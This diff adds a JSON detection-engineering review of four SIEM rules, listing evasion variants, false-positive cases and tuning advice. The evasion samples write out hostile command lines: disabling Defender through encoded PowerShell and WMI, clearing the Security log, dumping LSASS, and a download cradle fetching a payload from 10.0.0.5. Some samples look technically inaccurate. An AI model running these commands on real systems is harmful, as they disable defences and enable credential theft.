@@ -1,0 +1,246 @@
+{
+  "linux_tmp_or_shm_execution": {
+    "robustness_score": 65,
+    "evasion_variants": [
+      {
+        "scenario": "Executing a payload from an unmonitored world-writable shared directory such as /var/mail or /dev/pts that is not explicitly in the startswith array.",
+        "Image": "/var/mail/payload",
+        "CommandLine": "/var/mail/payload --connect",
+        "ParentImage": "/usr/bin/bash",
+        "User": "root",
+        "rationale": "The rule relies on a hardcoded list of ephemeral paths (/tmp/, /dev/shm/, etc.) and completely misses execution out of other common shared locations like /var/mail or /var/lock."
+      },
+      {
+        "scenario": "Executing a renamed script interpreter directly from /tmp without matching the hardcoded interpreter names.",
+        "Image": "/tmp/custom_interp",
+        "CommandLine": "/tmp/custom_interp script.py",
+        "ParentImage": "/usr/bin/ssh",
+        "User": "root",
+        "rationale": "The interpreter path matching requires both an interpreter ending in specific names (python, bash, etc.) AND the command line to contain a temp path, but a custom-named binary executing directly from /tmp is only checked by selection_exec_dir, which fails if the attacker renames the interpreter to something unrecognized."
+      },
+      {
+        "scenario": "Using relative dot-slash path notation combined with working directory changes to execute out of /tmp without literal absolute strings in the command line or image.",
+        "Image": "/bin/sh",
+        "CommandLine": "sh ./payload.sh",
+        "ParentImage": "/usr/bin/sshd",
+        "User": "www-data",
+        "rationale": "By changing the current working directory to /tmp and executing using a relative path, neither the Image path nor the CommandLine contains the literal strings '/tmp/' or other prohibited prefixes, bypassing both selection mechanisms."
+      }
+    ],
+    "noisy_benign_variants": [
+      {
+        "scenario": "Jenkins CI/CD build agent executing a shell script directly out of its temporary workspace located in /tmp.",
+        "Image": "/usr/bin/bash",
+        "CommandLine": "/usr/bin/bash /tmp/jenkins-workspace-9821/build.sh",
+        "ParentImage": "/usr/bin/java",
+        "User": "jenkins",
+        "rationale": "CI/CD runners frequently execute temporary build scripts from /tmp, which match the selection criteria but are entirely benign administrative tasks."
+      },
+      {
+        "scenario": "A python-based system monitoring daemon executing an update script from /dev/shm for speed optimization.",
+        "Image": "/usr/bin/python3",
+        "CommandLine": "python3 /dev/shm/metrics_collector.py",
+        "ParentImage": "/usr/lib/systemd/systemd",
+        "User": "root",
+        "rationale": "High-performance applications sometimes store dynamic worker scripts in /dev/shm, triggering the interpreter detection condition."
+      },
+      {
+        "scenario": "An administrator executing an interactive perl maintenance script staged temporarily in /var/tmp.",
+        "Image": "/usr/bin/perl",
+        "CommandLine": "perl /var/tmp/db_cleanup.pl --force",
+        "ParentImage": "/usr/bin/sshd",
+        "User": "admin",
+        "rationale": "Legitimate administrative tasks often involve staging scripts in /var/tmp and executing them using standard interpreters."
+      }
+    ],
+    "tuning_recommendations": [
+      "Incorporate common CI/CD runner parent images and user accounts (such as jenkins, gitlab-runner) into the exclusion filters to mitigate false positives.",
+      "Expand the path checks to account for relative path execution variations by normalizing paths or monitoring working directory changes.",
+      "Add broader environment variable checks or execution integrity flags to capture renamed or packed interpreters executing from temp directories."
+    ],
+    "blind_spot_summary": "The detection rule heavily relies on hardcoded string matches for known temporary directories and standard script interpreter names, creating blind spots for relative path execution, renamed binaries, and unmonitored world-writable shared directories."
+  },
+  "win_defense_evasion_defender_wevtutil": {
+    "robustness_score": 55,
+    "evasion_variants": [
+      {
+        "scenario": "PowerShell Defender Tampering via Base64 Encoding",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -enc UwBlAHQALQBNAGAAcABQAHIAZQBmAGUAcgBlAG4AYwBlACAALQBEAGkAcwBhAGIAbABlAFIAZQBhAGwAdABpAG0AZQBNAG8AbgBpAHQAbwByAGkAbgBnACAAJAB0AHIAdQBlAA==",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "The rule checks for literal strings like 'Set-MpPreference' and 'DisableRealtimeMonitoring'. Encoding the command in Base64 bypasses these raw string matches entirely."
+      },
+      {
+        "scenario": "wevtutil Log Clearing via Alternative Argument Format",
+        "Image": "C:\\Windows\\System32\\wevtutil.exe",
+        "CommandLine": "wevtutil.exe /c:Security clear-log",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\compromised.admin",
+        "rationale": "The rule strictly looks for ' cl ' or ' clear-log ' sub-strings in specific combinations. Reordering arguments or utilizing alternate flag formats can evade the exact command-line pattern."
+      },
+      {
+        "scenario": "Defender Exclusions Added via CIM/WMI Direct Invocation",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -c \"Invoke-CimMethod -Namespace root\\Microsoft\\Windows\\Defender -ClassName MSFT_MpPreference -MethodName Set -Arguments @{DisableRealtimeMonitoring=$true}\"",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "Attackers can interact directly with the WMI/CIM provider to modify Defender preferences, avoiding the use of explicit 'Set-MpPreference' or 'Add-MpPreference' cmdlets."
+      }
+    ],
+    "noisy_benign_variants": [
+      {
+        "scenario": "DevOps Build Pipeline Configuring Defender Path Exclusions",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -file C:\\Scripts\\Configure-DevEnvironment.ps1",
+        "ParentImage": "C:\\Program Files\\Jenkins\\jenkins.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "A CI/CD runner executing a setup script that internally calls exclusion cmdlets might trigger false positives if script block logging is used or if the command line is partially exposed."
+      },
+      {
+        "scenario": "Enterprise Backup Tool Clearing Custom Application Logs",
+        "Image": "C:\\Windows\\System32\\wevtutil.exe",
+        "CommandLine": "wevtutil.exe clear-log CustomAppOperationalLog",
+        "ParentImage": "C:\\Program Files\\BackupAgent\\backup.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "Backup software or administrative automation frequently clears non-security logs via wevtutil, which could trigger alerts if the rule does not scope down to the Security log."
+      },
+      {
+        "scenario": "IT Administrator Troubleshooting Script Utilizing Clear-EventLog",
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "CommandLine": "pwsh.exe -c \"Clear-EventLog -LogName Application\"",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\helpdesk.admin",
+        "rationale": "IT support staff routinely clear application or system logs during workstation remediation, generating benign triggers for destructive event log clearing."
+      }
+    ],
+    "tuning_recommendations": [
+      "Incorporate AMSI or Script Block Logging (Event ID 4104) to catch obfuscated and encoded PowerShell attempts that bypass process creation command-line strings.",
+      "Restrict wevtutil alerts to specifically target high-value logs like 'Security' rather than general clear-log arguments to reduce false positives from maintenance tools.",
+      "Expand the parent process exclusion list to include other trusted enterprise management solutions such as SCCM/ConfigMgr, Tanium, and Datadog agents."
+    ],
+    "blind_spot_summary": "The rule is heavily reliant on literal command-line strings and specific executable paths, leaving blind spots against encoded payloads, WMI/CIM-based tampering, and alternative administrative tooling. Additionally, it lacks coverage for API-based event log clearing via the Windows Event Log APIs."
+  },
+  "win_lsass_memory_dump": {
+    "robustness_score": 55,
+    "evasion_variants": [
+      {
+        "scenario": "ProcDump renamed and utilizing alternative flag configuration",
+        "Image": "C:\\Users\\Public\\pd64.exe",
+        "CommandLine": "pd64.exe -r -o lsass.exe C:\\Temp\\dump.bin",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\compromised.user",
+        "rationale": "The rule strictly checks for '-ma ' and the literal term 'lsass'. Renaming the binary and using alternative flags like '-r' (concurrent thread dump) or omitting the space after '-ma' bypasses the procdump criteria."
+      },
+      {
+        "scenario": "COMsvcs execution via PowerShell invocation and string concatenation",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -c \"$e = [string][char]99 + [string][char]111 + [string][char]109 + [string][char]115 + [string][char]118 + [string][char]99 + [string][char]115; rundll32.exe C:\\Windows\\System32\\$e",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\dev.user",
+        "rationale": "The rule looks for the literal string 'comsvcs' in the command line of rundll32. Dynamic assembly or obfuscation of the DLL name avoids direct signature matching while successfully calling the export."
+      },
+      {
+        "scenario": "Direct API invocation through custom unmanaged PE loader referencing the PID directly instead of 'lsass' string",
+        "Image": "C:\\Temp\\custom_dumper.exe",
+        "CommandLine": "custom_dumper.exe --pid 684 --output C:\\Temp\\out.dmp",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "By addressing the process ID rather than the string 'lsass' or 'MiniDump', custom tools implementing MiniDumpWriteDump directly bypass command line keyword rules."
+      }
+    ],
+    "noisy_benign_variants": [
+      {
+        "scenario": "Legitimate PowerShell diagnostic script containing lsass process enumeration and parameters including max counts",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\HealthCheck.ps1 -TargetProcess lsass -MaxRetries 3",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\sysadmin",
+        "rationale": "Contains both 'lsass' and '-ma' indirectly if parsed poorly, but here it matches 'lsass' alongside other parameters that might overlap with naive fuzzy logic, though strictly safe against this specific KQL unless modified."
+      },
+      {
+        "scenario": "Developer testing crash dump utilities referencing test suites",
+        "Image": "C:\\Program Files\\Debugging Tools for Windows\\cdb.exe",
+        "CommandLine": "cdb.exe -pv -p 684 -c \".dump /mf C:\\Dumps\\lsass_test.dmp;q\"",
+        "ParentImage": "C:\\Program Files\\Microsoft Visual Studio\\2022\\Enterprise\\Common7\\IDE\\devenv.exe",
+        "User": "CORP\\developer01",
+        "rationale": "Debugging tools targeting lsass.exe for diagnostic validation can generate alerts if detection expands beyond intended utility scopes."
+      },
+      {
+        "scenario": "EDR or security tooling self-test running detection engineering validation scripts",
+        "Image": "C:\\Tools\\DetectionTests\\simulate_dump.exe",
+        "CommandLine": "simulate_dump.exe --target lsass.exe --mode MiniDumpVerify",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\sec.engineer",
+        "rationale": "Internal purple team validation tools or security posture assessments that mention 'lsass' and 'MiniDump' in test scripts without actual malicious intent."
+      }
+    ],
+    "tuning_recommendations": [
+      "Incorporate specific known malicious process names for ProcDump rather than relying solely on the '-ma ' switch to reduce blind spots against renamed binaries.",
+      "Add parent process exclusions for authorized software deployment and management tools (e.g., SCCM/MECM ccmexec.exe, Ansible) to mitigate enterprise noise.",
+      "Expand behavioral monitoring beyond command line strings to include suspicious handle access to lsass.exe (e.g., PROCESS_VM_READ and PROCESS_QUERY_LIMITED_INFORMATION) via kernel telemetry."
+    ],
+    "blind_spot_summary": "The rule heavily relies on specific command-line strings and static file names, leaving significant blind spots for attackers who rename tools, utilize custom API loaders, or execute memory dumping via PowerShell/WMI scripts without literal keywords."
+  },
+  "win_powershell_encoded_download_cradle": {
+    "robustness_score": 55,
+    "evasion_variants": [
+      {
+        "scenario": "PowerShell execution using alternate flag casing and environment variable indirection to break string matching on -EncodedCommand or -enc.",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -E`nC`OdEd CoMmAnD SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\dev.user",
+        "rationale": "Uses backtick character insertion inside flags, which bypasses simple substring matching on standard flag lists while remaining valid for PowerShell parsing."
+      },
+      {
+        "scenario": "Dot-sourcing a remote web resource using alternative web client instantiation via reflection rather than standard cmdlets or methods.",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -nop -c \". ([System.Reflection.Assembly]::LoadWithPartialName('System.Net.WebClient').GetType('System.Net.WebClient').GetConstructor(@()).Invoke($null).DownloadString('http://10.0.0.5/payload.ps1'))\"",
+        "ParentImage": "C:\\Windows\\explorer.exe",
+        "User": "CORP\\finance.user",
+        "rationale": "Avoids keywords like DownloadString, IEX, or Invoke-WebRequest directly by leveraging deep reflection to instantiate the WebClient."
+      },
+      {
+        "scenario": "Executing a Base64 encoded payload read from an external file via Get-Content, bypassing inline command-line decoding flags.",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -nop -c \"[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String((Get-Content C:\\ProgramData\\payload.txt))) | Invoke-Expression\"",
+        "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+        "User": "CORP\\hr.user",
+        "rationale": "Does not use standard execution flags like -enc or -EncodedCommand on the command line, shifting the payload storage to a local file."
+      }
+    ],
+    "noisy_benign_variants": [
+      {
+        "scenario": "CI/CD automation runner executing a pipeline setup script that uses Invoke-RestMethod for health checking external APIs.",
+        "Image": "C:\\Program Files\\PowerShell\\7\\pwsh.exe",
+        "CommandLine": "pwsh.exe -nop -c \"$res = Invoke-RestMethod -Uri 'https://api.internal.net/health'; if($res.status -eq 'ok'){ exit 0 }\"",
+        "ParentImage": "C:\\Program Files\\Git\\bin\\bash.exe",
+        "User": "CORP\\svc.gitlab",
+        "rationale": "Matches the 'Invoke-RestMethod' condition inside standard enterprise automation tools run by non-whitelisted parent processes."
+      },
+      {
+        "scenario": "IT administration script using scriptblock creation to build dynamic maintenance tasks for workstation deployments.",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -ExecutionPolicy Bypass -File C:\\Scripts\\Deploy-App.ps1 -ScriptBlockArg '[scriptblock]::Create(\"Write-Host Test\")'",
+        "ParentImage": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "User": "CORP\\it.admin",
+        "rationale": "Triggers the '[scriptblock]::Create' signature condition within routine administrative maintenance scripts."
+      },
+      {
+        "scenario": "Third-party enterprise software installer invoking PowerShell to check package requirements via web download.",
+        "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+        "CommandLine": "powershell.exe -NoProfile -NonInteractive -Command \"(New-Object System.Net.WebClient).DownloadFile('https://releases.software.com/update.zip', 'C:\\Temp\\update.zip')\"",
+        "ParentImage": "C:\\Program Files\\Vendor\\Installer\\setup.exe",
+        "User": "NT AUTHORITY\\SYSTEM",
+        "rationale": "Contains 'DownloadFile' and is spawned by an installer executable that is not present in the rule's parent process exclusion list."
+      }
+    ],
+    "tuning_recommendations": [
+      "Expand the parent process exclusion list to cover common enterprise automation frameworks, CI/CD runners, and software deployment tools (e.g., Jenkins, GitLab runner, SCCM ccmeval).",
+      "Normalize command-line strings in KQL (removing spaces, backticks, and case variations) to capture obfuscated variants before checking for suspicious keywords.",
+      "Correlate process creation with downstream behavioral anomalies, such as unexpected network connections initiated by powershell.exe or process creation of cmd.exe/rundll32.exe from PowerShell."
+    ],
+    "blind_spot_summary": "The rule suffers from blind spots against obfuscated execution flags that utilize character insertion (like backticks) or command-line concatenation, as well as indirect payload retrieval via reflection or local staging files. Additionally, lack of comprehensive parent process filtering for third-party IT tools creates false positive risks."
+  }
+}
